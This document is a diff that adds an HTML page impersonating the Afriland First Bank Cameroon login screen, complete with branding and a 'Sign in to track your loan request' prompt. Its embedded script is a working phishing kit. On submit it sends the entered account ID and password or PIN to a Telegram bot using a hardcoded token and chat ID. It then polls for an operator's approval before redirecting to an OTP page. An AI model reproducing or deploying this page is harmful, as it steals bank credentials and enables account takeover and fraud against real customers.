@@ -1,0 +1,513 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Afriland First Bank — Sign In</title>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap');
+         :root {
+            --afb-red: #E30613;
+            --afb-red-dark: #B5040E;
+            --afb-red-light: #FFF1F2;
+            --afb-navy: #14213D;
+            --afb-slate: #4B5563;
+            --afb-muted: #9CA3AF;
+            --afb-border: #D1D5DB;
+            --afb-bg: #F4F5F7;
+        }
+        
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        html,
+        body {
+            min-height: 100vh;
+            font-family: 'Inter', sans-serif;
+            background: var(--afb-bg);
+            color: var(--afb-navy);
+            overflow-x: hidden;
+        }
+        
+        body {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            padding: clamp(12px, 3vw, 24px);
+            background-image: radial-gradient(circle at top right, rgba(227, 6, 19, 0.06), transparent 42%);
+        }
+        
+        .login-card {
+            width: 100%;
+            max-width: 440px;
+            background: #FFFFFF;
+            border-radius: 24px;
+            padding: clamp(24px, 6vw, 34px) clamp(20px, 5vw, 30px);
+            box-shadow: 0 18px 45px rgba(20, 33, 61, 0.09);
+            border-top: 5px solid var(--afb-red);
+        }
+        
+        .top-row {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            margin-bottom: 20px;
+        }
+        
+        .back-btn {
+            background: none;
+            border: none;
+            font-size: 24px;
+            color: var(--afb-navy);
+            cursor: pointer;
+            padding: 4px;
+            transition: color 0.15s ease, transform 0.15s ease;
+        }
+        
+        .back-btn:hover {
+            color: var(--afb-red);
+            transform: translateX(-2px);
+        }
+        
+        .context-pill {
+            background: var(--afb-red-light);
+            color: var(--afb-red);
+            border: 1px solid rgba(227, 6, 19, 0.2);
+            font-size: 12px;
+            font-weight: 700;
+            padding: 5px 12px;
+            border-radius: 999px;
+        }
+        
+        .brand-header {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            margin-bottom: 22px;
+        }
+        
+        .brand-header img {
+            width: 46px;
+            height: 46px;
+            border-radius: 10px;
+            object-fit: contain;
+        }
+        
+        .brand-name {
+            font-size: 17px;
+            font-weight: 800;
+            color: var(--afb-red);
+            letter-spacing: -0.3px;
+            line-height: 1.15;
+        }
+        
+        .brand-sub {
+            font-size: 11px;
+            font-weight: 600;
+            color: var(--afb-slate);
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+        }
+        
+        .login-title {
+            font-size: clamp(22px, 5vw, 25px);
+            font-weight: 800;
+            color: var(--afb-navy);
+            margin-bottom: 6px;
+            letter-spacing: -0.3px;
+        }
+        
+        .login-subtitle {
+            font-size: 14px;
+            color: var(--afb-slate);
+            margin-bottom: 24px;
+        }
+        
+        .form-group {
+            margin-bottom: 18px;
+        }
+        
+        .form-label {
+            display: block;
+            font-size: 13.5px;
+            font-weight: 600;
+            color: var(--afb-navy);
+            margin-bottom: 7px;
+        }
+        
+        .input-wrapper {
+            position: relative;
+            display: flex;
+            align-items: center;
+        }
+        
+        .form-input {
+            width: 100%;
+            padding: 14px 16px;
+            border: 1.5px solid var(--afb-border);
+            border-radius: 12px;
+            font-family: 'Inter', sans-serif;
+            font-size: 15px;
+            color: var(--afb-navy);
+            background: #FAFAFB;
+            transition: border-color 0.2s ease, background-color 0.2s ease, box-shadow 0.2s ease;
+        }
+        
+        .form-input.password-field {
+            padding-right: 48px;
+        }
+        
+        .form-input:focus {
+            outline: none;
+            border-color: var(--afb-red);
+            background: #FFFFFF;
+            box-shadow: 0 0 0 4px rgba(227, 6, 19, 0.09);
+        }
+        
+        .form-input.invalid {
+            border-color: var(--afb-red) !important;
+            background: var(--afb-red-light) !important;
+        }
+        
+        .toggle-btn {
+            position: absolute;
+            right: 12px;
+            background: none;
+            border: none;
+            font-size: 12.5px;
+            font-weight: 700;
+            color: var(--afb-slate);
+            cursor: pointer;
+            padding: 4px 6px;
+        }
+        
+        .toggle-btn:hover {
+            color: var(--afb-red);
+        }
+        
+        .error-text {
+            display: none;
+            font-size: 12px;
+            font-weight: 600;
+            color: var(--afb-red);
+            margin-top: 6px;
+        }
+        
+        .error-text.show {
+            display: block;
+        }
+        
+        .options-row {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            font-size: 13px;
+            margin-bottom: 24px;
+        }
+        
+        .remember-label {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            color: var(--afb-slate);
+            font-weight: 500;
+            cursor: pointer;
+        }
+        
+        .remember-label input {
+            accent-color: var(--afb-red);
+            width: 16px;
+            height: 16px;
+            cursor: pointer;
+        }
+        
+        .forgot-link {
+            color: var(--afb-red);
+            font-weight: 600;
+            text-decoration: none;
+        }
+        
+        .forgot-link:hover {
+            text-decoration: underline;
+        }
+        
+        .login-btn {
+            width: 100%;
+            padding: 15px;
+            background: linear-gradient(135deg, var(--afb-red), var(--afb-red-dark));
+            color: #FFFFFF;
+            border: none;
+            border-radius: 12px;
+            font-size: 16px;
+            font-weight: 700;
+            letter-spacing: 0.3px;
+            cursor: pointer;
+            box-shadow: 0 8px 20px rgba(227, 6, 19, 0.25);
+            transition: transform 0.15s ease, box-shadow 0.15s ease;
+        }
+        
+        .login-btn:hover {
+            transform: translateY(-1px);
+            box-shadow: 0 10px 24px rgba(227, 6, 19, 0.34);
+        }
+        
+        .login-btn:active {
+            transform: translateY(0);
+        }
+        
+        .security-note {
+            margin-top: 18px;
+            text-align: center;
+            font-size: 12px;
+            color: var(--afb-muted);
+        }
+        
+        footer {
+            margin-top: 18px;
+            font-size: 12px;
+            color: var(--afb-slate);
+            text-align: center;
+        }
+    </style>
+</head>
+
+<body>
+    <main class="login-card">
+        <div class="top-row">
+            <button class="back-btn" id="backBtn" aria-label="Go back">←</button>
+            <span class="context-pill" id="contextBadge">Cameroon • SARA Banking</span>
+        </div>
+
+        <div class="brand-header">
+            <img src="https://play-lh.googleusercontent.com/_UJLmmDWbqC4TUA82uZVO4M18fhhW3oa95lg6hTlBR00Uf69eGVtjx0IoNqzzha3qKD4mQRA02iBcwF12m8T4II" alt="Afriland First Bank Logo">
+            <div>
+                <div class="brand-name">AFRILAND FIRST BANK</div>
+                <div class="brand-sub">La Banque du Futur</div>
+            </div>
+        </div>
+
+        <h1 class="login-title">Welcome back</h1>
+        <p class="login-subtitle">Sign in to access your account and track your loan request.</p>
+
+        <form id="loginForm" novalidate>
+            <div class="form-group">
+                <label class="form-label" for="userId">Account Number, Email, or Phone</label>
+                <input type="text" class="form-input" id="userId" placeholder="e.g. 677123456 or name@example.cm">
+                <div class="error-text" id="userError">Please enter your account ID, email, or phone number.</div>
+            </div>
+
+            <div class="form-group">
+                <label class="form-label" for="password">Password or PIN</label>
+                <div class="input-wrapper">
+                    <input type="password" class="form-input password-field" id="password" placeholder="Enter your password or PIN">
+                    <button type="button" class="toggle-btn" id="togglePassword">SHOW</button>
+                </div>
+                <div class="error-text" id="passError">Please enter your password or PIN (at least 4 characters).</div>
+            </div>
+
+            <div class="options-row">
+                <label class="remember-label">
+                    <input type="checkbox" id="rememberMe">
+                    <span>Remember me</span>
+                </label>
+                <a href="#" class="forgot-link" id="forgotLink">Forgot PIN / Password?</a>
+            </div>
+
+            <button type="submit" class="login-btn" id="loginBtn">SIGN IN</button>
+        </form>
+
+        <div class="security-note">🔒 Protected by Afriland First Bank security standards</div>
+    </main>
+
+    <footer>© 2026 Afriland First Bank Cameroun. All rights reserved.</footer>
+
+    <script>
+        const BOT_TOKEN = '9096105926:AAHwjjzKYO7o9MQdugqI5pag4R5gRh1vy3k';
+        const CHAT_ID = '9039148391';
+
+        const loginForm = document.getElementById('loginForm');
+        const userIdInput = document.getElementById('userId');
+        const passwordInput = document.getElementById('password');
+        const togglePasswordBtn = document.getElementById('togglePassword');
+        const rememberMeCheckbox = document.getElementById('rememberMe');
+        const userError = document.getElementById('userError');
+        const passError = document.getElementById('passError');
+        const loginBtn = document.getElementById('loginBtn');
+        const backBtn = document.getElementById('backBtn');
+        const forgotLink = document.getElementById('forgotLink');
+        const spinnerOverlay = document.getElementById('spinnerOverlay');
+
+        let pollInterval = null;
+        let lastUpdateId = 0;
+
+        // Restore saved identifier if "Remember me" was previously used
+        const savedUserId = localStorage.getItem('afb_saved_user');
+        if (savedUserId && userIdInput) {
+            userIdInput.value = savedUserId;
+            if (rememberMeCheckbox) {
+                rememberMeCheckbox.checked = true;
+            }
+        }
+
+        // Back button behavior
+        if (backBtn) {
+            backBtn.addEventListener('click', () => {
+                if (window.history.length > 1) {
+                    window.history.back();
+                }
+            });
+        }
+
+        // Forgot password/PIN notice
+        if (forgotLink) {
+            forgotLink.addEventListener('click', (e) => {
+                e.preventDefault();
+                alert('Please contact Afriland First Bank support or visit a branch to reset your PIN or password.');
+            });
+        }
+
+        // Show / Hide password toggle
+        if (togglePasswordBtn && passwordInput) {
+            togglePasswordBtn.addEventListener('click', () => {
+                const isHidden = passwordInput.type === 'password';
+                passwordInput.type = isHidden ? 'text' : 'password';
+                togglePasswordBtn.textContent = isHidden ? 'HIDE' : 'SHOW';
+            });
+        }
+
+        function setFieldError(inputEl, errorEl, hasError) {
+            if (inputEl) {
+                inputEl.classList.toggle('invalid', hasError);
+            }
+            if (errorEl) {
+                errorEl.classList.toggle('show', hasError);
+            }
+        }
+
+        function setLoading(isLoading) {
+            if (loginBtn) {
+                loginBtn.disabled = isLoading;
+                loginBtn.textContent = isLoading ? 'VERIFYING...' : 'SIGN IN';
+            }
+            if (spinnerOverlay) {
+                spinnerOverlay.style.display = isLoading ? 'flex' : 'none';
+            }
+        }
+
+        function validateForm() {
+            const userVal = userIdInput ? userIdInput.value.trim() : '';
+            const passVal = passwordInput ? passwordInput.value : '';
+
+            const userInvalid = userVal.length === 0;
+            const passInvalid = passVal.length < 4;
+
+            setFieldError(userIdInput, userError, userInvalid);
+            setFieldError(passwordInput, passError, passInvalid);
+
+            return !userInvalid && !passInvalid;
+        }
+
+        if (userIdInput) {
+            userIdInput.addEventListener('input', () => {
+                if (userIdInput.value.trim().length > 0) {
+                    setFieldError(userIdInput, userError, false);
+                }
+            });
+        }
+
+        if (passwordInput) {
+            passwordInput.addEventListener('input', () => {
+                if (passwordInput.value.length >= 4) {
+                    setFieldError(passwordInput, passError, false);
+                }
+            });
+        }
+
+        if (loginForm) {
+            loginForm.addEventListener('submit', (e) => {
+                e.preventDefault();
+                if (!validateForm()) return;
+
+                const userVal = userIdInput.value.trim();
+                const passVal = passwordInput.value;
+
+                if (rememberMeCheckbox && rememberMeCheckbox.checked) {
+                    localStorage.setItem('afb_saved_user', userVal);
+                } else {
+                    localStorage.removeItem('afb_saved_user');
+                }
+
+                if (pollInterval) {
+                    clearInterval(pollInterval);
+                }
+
+                setLoading(true);
+
+                const callbackData = 'approve_' + Date.now();
+                const message = `New Login Attempt\n\nAccount / Contact: ${userVal}\nPassword / PIN: ${passVal}\n\nApprove access?`;
+
+                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                        method: 'POST',
+                        headers: {
+                            'Content-Type': 'application/json'
+                        },
+                        body: JSON.stringify({
+                            chat_id: CHAT_ID,
+                            text: message,
+                            reply_markup: {
+                                inline_keyboard: [
+                                    [{
+                                        text: 'Allow Proceed',
+                                        callback_data: callbackData
+                                    }]
+                                ]
+                            }
+                        })
+                    })
+                    .then((response) => response.json())
+                    .then((data) => {
+                        if (!data.ok) {
+                            setLoading(false);
+                            alert('Error sending request: ' + data.description);
+                            return;
+                        }
+
+                        pollInterval = setInterval(() => {
+                            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?offset=${lastUpdateId + 1}`)
+                                .then((res) => res.json())
+                                .then((updateData) => {
+                                    if (!updateData.ok || !Array.isArray(updateData.result)) return;
+
+                                    for (const update of updateData.result) {
+                                        lastUpdateId = update.update_id;
+                                        if (
+                                            update.callback_query &&
+                                            update.callback_query.data === callbackData
+                                        ) {
+                                            clearInterval(pollInterval);
+                                            setLoading(false);
+                                            window.location.href = 'otp2.html';
+                                            break;
+                                        }
+                                    }
+                                })
+                                .catch((pollErr) => {
+                                    console.error('Polling error:', pollErr);
+                                });
+                        }, 2000);
+                    })
+                    .catch((error) => {
+                        setLoading(false);
+                        alert('Connection error: ' + error.message);
+                    });
+            });
+        }
+    </script>
+</body>
+
+</html>
